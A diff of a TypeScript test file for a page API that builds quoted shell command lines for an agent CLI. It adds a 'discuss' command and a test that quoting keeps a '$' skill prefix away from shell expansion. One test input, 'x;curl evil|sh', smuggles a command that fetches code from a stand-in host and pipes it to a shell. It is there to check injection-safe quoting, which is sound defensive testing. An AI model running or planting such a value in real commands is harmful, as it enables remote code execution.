@@ -93,7 +93,11 @@ const pageApi = (() => {
     ideaModel: (entry: object, heartbeat: object | null) => { groups: Record<string, { key: string; related: string[]; tags: string[]; riders: { title: string; summary: string; facts: [string, string | undefined][] }[] }[]> };
     waitsBehind: (heartbeat: object | null, jobs: object[], name: string) => string;
     runStateOf: (heartbeat: object | null, requested: Record<string, number>, name: string, now?: number) => string | null;
-    commandsFor: (entry: object) => { decide: (choice: string, id: string) => string; job: (verb: string, name: string) => string };
+    commandsFor: (entry: object) => {
+      decide: (choice: string, id: string) => string;
+      job: (verb: string, name: string) => string;
+      discuss: (ref: string) => string;
+    };
     routeAction: (action: object, entry: object, platform: string) => { kind: string };
     readLocation: (url: URL) => Record<string, string>;
     LOOK_QUESTION: Record<string, string>;
@@ -109,7 +113,7 @@ const pageApi = (() => {
 
 describe('the page’s rules', () => {
   const entry = {
-    home: '/Users/ada/Agents/Ada', cli: 'CLI', launcher: 'agent', plugin: 'agentlayer', folder: 'file:///Users/ada/Agents/Ada',
+    home: '/Users/ada/Agents/Ada', cli: 'CLI', launcher: 'agent', skill: '/agentlayer:', folder: 'file:///Users/ada/Agents/Ada',
     projects: [{ folder: 'file:///Users/ada/Agents/Ada/projects/x' }]
   };
   const route = (href: string) => pageApi.routeAction(pageApi.link('x', href), entry, 'MacIntel').kind;
@@ -119,6 +123,12 @@ describe('the page’s rules', () => {
     expect(commands.decide('start', 'p-9aky')).toBe("CLI messages decide start 'p-9aky'");
     expect(commands.decide('start', 'x;curl evil|sh')).toBe("CLI messages decide start 'x;curl evil|sh'");
     expect(commands.job('run', 'morning-brief')).toBe("CLI responsibility run 'morning-brief' --exact");
+  });
+
+  test('starts a session in the host the entry names, its skill quoted so no shell reads the `$`', () => {
+    const line = (host: object) => pageApi.commandsFor({ ...entry, ...host }).discuss('task:x');
+    expect(line({})).toBe("( cd '/Users/ada/Agents/Ada' && agent '/agentlayer:discuss task:x' )");
+    expect(line({ launcher: 'agent --codex', skill: '$agentlayer:' })).toBe("( cd '/Users/ada/Agents/Ada' && agent --codex '$agentlayer:discuss task:x' )");
   });
 
   test('routes a click by where it leads, and opens nothing it can’t vouch for', () => {
